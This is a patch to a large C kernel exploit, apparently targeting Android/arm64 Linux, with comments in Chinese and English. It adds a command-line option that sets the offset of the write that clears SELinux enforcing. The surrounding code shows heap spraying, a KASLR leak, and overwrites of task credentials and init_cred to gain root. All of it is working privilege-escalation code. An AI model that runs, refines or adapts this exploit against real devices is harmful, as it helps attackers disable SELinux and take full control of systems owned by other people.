@@ -465,6 +465,7 @@ static _Atomic long g_send_bytes[SPRAY_THREADS];
 static _Atomic int g_burst, g_stop_spray, g_spray_tids[SPRAY_THREADS];
 static int g_page_id_alloc, g_page_id_free;   /* --page-alloc-id / --page-free-id */
 static int g_attempts = 1;                    /* --attempts：test/sel/vr 重试次数 */
+static int g_sel_off = -7;                      /* -t：selinux_state 写偏移（s8，默认 -7） */
 /*
  * 【为什么默认从 4 改成 1】
  * 参考实现 exploit/timer.c 开头写得很清楚：
@@ -3220,7 +3221,8 @@ static void run_plant(unsigned long long target, int mode,
 			 * device, while the image mapping is writable .bss.
 			 */
 			if (target == 0)
-				target = SELINUX_STATE_STATIC + g_slide - 7;
+				target = SELINUX_STATE_STATIC + g_slide +
+				(unsigned long long) (long long) g_sel_off;
 		}
 		for (int i = 0; i < nrec; i++)
 			if (ptrs[i] >= base && ptrs[i] < 0xffffffc000000000ULL)
@@ -5706,12 +5708,13 @@ static int sel_mode(unsigned char *raw)
 
 	/*
 	 * 0 = sentinel: run_plant() resolves it to
-	 * SELINUX_STATE_STATIC + slide - 7 once the trace leak has produced the
+	 * SELINUX_STATE_STATIC + slide + g_sel_off once the trace leak has produced the
 	 * KASLR slide.  No linear-map alias delta is involved.
 	 */
 	target = 0;
 	logf("=== sel: clear selinux enforcing ===\n");
-	logf("  target=slide-relative selinux_state-7 (resolved after the leak)\n");
+	logf("  target=slide-relative selinux_state%+d (resolved after the leak)\n",
+	      g_sel_off);
 	for (int a = 0; a < 6; a++) {
 		int ev;
 
@@ -6674,7 +6677,7 @@ static int root_mode(unsigned char *raw)
 					: ((k == S_FAKE || k == S_UROOT) ? 1 : 3);
 
 		if (st[k].alias == 1)
-			tgt = ALIAS_SELINUX_STATE - 7;
+			tgt = (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off);
 		else if (st[k].alias == 2)
 			tgt = ALIAS_SYS_EXIT_FUNCS;
 		else if (st[k].alias == 3)
@@ -7393,8 +7396,8 @@ retry_leak:
 			int ev2;
 
 			logf("[+] selinux plant %d/6 target=%#llx\n", a + 1,
-			     ALIAS_SELINUX_STATE - 7);
-			if (stage_write(ALIAS_SELINUX_STATE - 7, 0, "selinux", raw,
+			     (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off));
+			if (stage_write((ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off), 0, "selinux", raw,
 					1, NULL) != 0) {
 				logf("[-] selinux plant miss\n");
 				drain_pool();
@@ -8700,7 +8703,7 @@ int main(int argc, char **argv)
 				sel_ok = 1;
 		if (!sel_ok) {
 			fprintf(stderr,
-				"selinux-only build; usage: %s [--page-alloc-id N] sel\n",
+				"selinux-only build; usage: %s [--page-alloc-id N] [-t OFF] sel\n",
 				argv[0]);
 			return 2;
 		}
@@ -8972,6 +8975,19 @@ int main(int argc, char **argv)
 			g_base_override = strtoull(argv[i + 1], NULL, 16);
 		else if (!strcmp(argv[i], "--attempts"))
 			g_attempts = atoi(argv[i + 1]);
+		else if (!strcmp(argv[i], "-t") && argv[i + 1]) {
+			long v = strtol(argv[i + 1], NULL, 0);
+
+			if (v < -128 || v > 255) {
+				fprintf(stderr,
+					"-t: offset must fit in 8 bits (got %s)\n",
+					argv[i + 1]);
+				return 2;
+			}
+			if (v > 127)
+				v -= 256;	/* u8 写法：249 == -7 */
+			g_sel_off = (int) v;
+		}
 		else if (!strcmp(argv[i], "--settle"))
 			g_settle_ms = atoi(argv[i + 1]);
 		else if (!strcmp(argv[i], "--layout"))
@@ -9108,7 +9124,7 @@ int main(int argc, char **argv)
 		logf("\n  MemTotal=%llu KB\n", mem_total_kb());
 		logf("  base (固定) = %#llx   -> pfn = (VA - base) >> 12\n", g_base);
 		logf("  vr      alias = %#llx\n", ALIAS_SYS_EXIT_FUNCS);
-		logf("  selinux alias = %#llx\n", ALIAS_SELINUX_STATE - 7);
+		logf("  selinux alias = %#llx\n", (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off));
 		logf("  init_cred     = %#llx\n", ALIAS_INIT_CRED);
 		return 0;
 	}
@@ -9265,7 +9281,7 @@ int main(int argc, char **argv)
 		logf("  task->cred 写入点 = %#llx\n",
 		     task ? task + OFF_TASK_CRED : 0ULL);
 		logf("  vr target         = %#llx\n", ALIAS_SYS_EXIT_FUNCS);
-		logf("  selinux target    = %#llx\n", ALIAS_SELINUX_STATE - 7);
+		logf("  selinux target    = %#llx\n", (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off));
 		logf("  panic_on_warn     = %#llx\n", ALIAS_PANIC_ON_WARN);
 		logf("  panic 读数        = ");
 		{
